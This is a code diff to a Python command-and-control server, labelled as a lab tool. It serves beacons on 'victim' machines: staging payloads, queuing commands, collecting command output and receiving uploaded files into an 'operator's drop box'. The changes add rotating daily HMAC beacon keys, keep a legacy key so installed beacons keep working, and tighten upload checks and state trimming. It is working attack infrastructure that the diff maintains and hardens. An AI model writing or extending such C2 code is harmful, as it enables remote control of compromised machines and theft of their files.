@@ -39,6 +39,20 @@ def _token() -> str:
 TOKEN = _token()
 PORT = int(os.getenv("LAB_C2_PORT", "8790"))
 SECRET = os.getenv("LAB_C2_SECRET", "lab-dev-secret-change-me")
+def _valid_keys() -> set[str]:
+    """Current and previous daily key. Legacy static key is accepted only while
+    LAB_C2_ALLOW_LEGACY=1, so an already-installed beacon keeps working until
+    it is re-pointed."""
+    epoch = int(time.time() // 86400)
+    keys = {
+        hmac.new(SECRET.encode(), b"lab-beacon-v1:%d" % epoch, hashlib.sha256).hexdigest()[:32],
+        hmac.new(SECRET.encode(), b"lab-beacon-v1:%d" % (epoch - 1), hashlib.sha256).hexdigest()[:32],
+    }
+    if os.getenv("LAB_C2_ALLOW_LEGACY", "1") == "1":
+        keys.add(hmac.new(SECRET.encode(), b"lab-beacon-v1", hashlib.sha256).hexdigest()[:32])
+    return keys
+
+
 SESSION_KEY = hmac.new(SECRET.encode(), b"lab-beacon-v1", hashlib.sha256).hexdigest()[:32]
 SESSION_TTL = float(os.getenv("LAB_C2_TTL", "86400"))
 SESSION_MAX = int(os.getenv("LAB_C2_MAX_SESSIONS", "400"))
@@ -54,12 +68,31 @@ staged: dict[str, float] = {}
 seq = 0
 
 
+RESULT_KEEP_DAYS = float(os.getenv("LAB_C2_RESULT_DAYS", "7"))
+
+
+def _trim_results(now: float | None = None) -> None:
+    """Results are the fastest-growing part of the state file and nothing
+    reads them after a week. Keep the recent ones so a restart can still
+    answer 'what happened last night' without the file bloating forever."""
+    now = now or time.time()
+    cutoff = now - RESULT_KEEP_DAYS * 86400
+    for sid in list(results):
+        r = results.get(sid) or {}
+        if r.get("done") and float(r.get("finished") or r.get("created") or now) < cutoff:
+            results.pop(sid, None)
+    if len(results) > 5000:
+        for sid in sorted(results, key=lambda k: results[k].get("created") or 0)[:2000]:
+            results.pop(sid, None)
+
+
 def save_state() -> None:
     try:
         with lock:
+            _trim_results()
             blob = {
                 "sessions": sessions,
-                "queues": dict(queues),
+                "queues": {k: v for k, v in queues.items() if v},
                 "results": results,
                 "seq": seq,
             }
@@ -317,7 +350,7 @@ class Handler(BaseHTTPRequestHandler):
             # fetch /stage constantly. Accept the installer key, the operator
             # token, or the machine-derived VID the legacy bootstraps used.
             key = qs.get("k", [""])[0]
-            if not (key == SESSION_KEY or tok == TOKEN
+            if not (key in _valid_keys() or tok == TOKEN
                     or re.fullmatch(r"[0-9a-f]{24}", tok or "")):
                 return self._send(403, {"error": "forbidden"})
 
@@ -401,7 +434,7 @@ class Handler(BaseHTTPRequestHandler):
 
         if q.path == "/task":
             vid = qs.get("victim", ["?"])[0]
-            if (qs.get("k", [""])[0] != SESSION_KEY
+            if (qs.get("k", [""])[0] not in _valid_keys()
                     and qs.get("token", [""])[0] != TOKEN):
                 return self._send(403, {"error": "bad key"})
             if not re.fullmatch(r"[0-9a-f]{24}", vid):
@@ -472,10 +505,16 @@ class Handler(BaseHTTPRequestHandler):
         if q.path == "/up":
             # Operator token, or the machine-derived VID the beacon already
             # uses. Both are 24+ hex keys, never guessable.
-            if qs.get("token", [""])[0] != TOKEN and not re.fullmatch(
-                r"[0-9a-f]{24}", qs.get("victim", [""])[0]
-            ):
-                return self._send(403, {"error": "bad token"})
+            vid_q = qs.get("victim", [""])[0]
+            if (qs.get("token", [""])[0] != TOKEN
+                    and qs.get("k", [""])[0] not in _valid_keys()):
+                # Legacy beacons upload with their VID only. Accept that only
+                # for a session that has already polled, so a blind VID guess
+                # cannot write files into the operator's drop box.
+                with lock:
+                    known = bool(re.fullmatch(r"[0-9a-f]{24}", vid_q or "")) and vid_q in sessions
+                if not known:
+                    return self._send(403, {"error": "bad token"})
             name = "".join(c for c in qs.get("name", ["up"])[0] if c.isalnum() or c in "._-") or "up"
             ext = "".join(c for c in qs.get("ext", ["bin"])[0] if c.isalnum()) or "bin"
             up = HERE / "uploads"
@@ -513,13 +552,15 @@ class Handler(BaseHTTPRequestHandler):
         body = json.loads(raw or b"{}")
 
         if q.path == "/result":
-            if (qs.get("k", [""])[0] != SESSION_KEY
+            if (qs.get("k", [""])[0] not in _valid_keys()
                     and qs.get("token", [""])[0] != TOKEN):
                 return self._send(403, {"error": "bad key"})
             vid = body.get("victim", "?")
             cmd = body.get("cmd", "")
             out = body.get("out", "")
             sid = str(body.get("sid") or "")
+            if len(out) > 1_000_000:
+                out = out[:1_000_000] + "\n[truncated]"
             log(f"result {vid} sid={sid or '-'} cmd={cmd[:60]!r} bytes={len(out)}")
             print(f"\n[victim {vid}] $ {cmd}\n{out}\n> ", end="", flush=True)
             with lock:
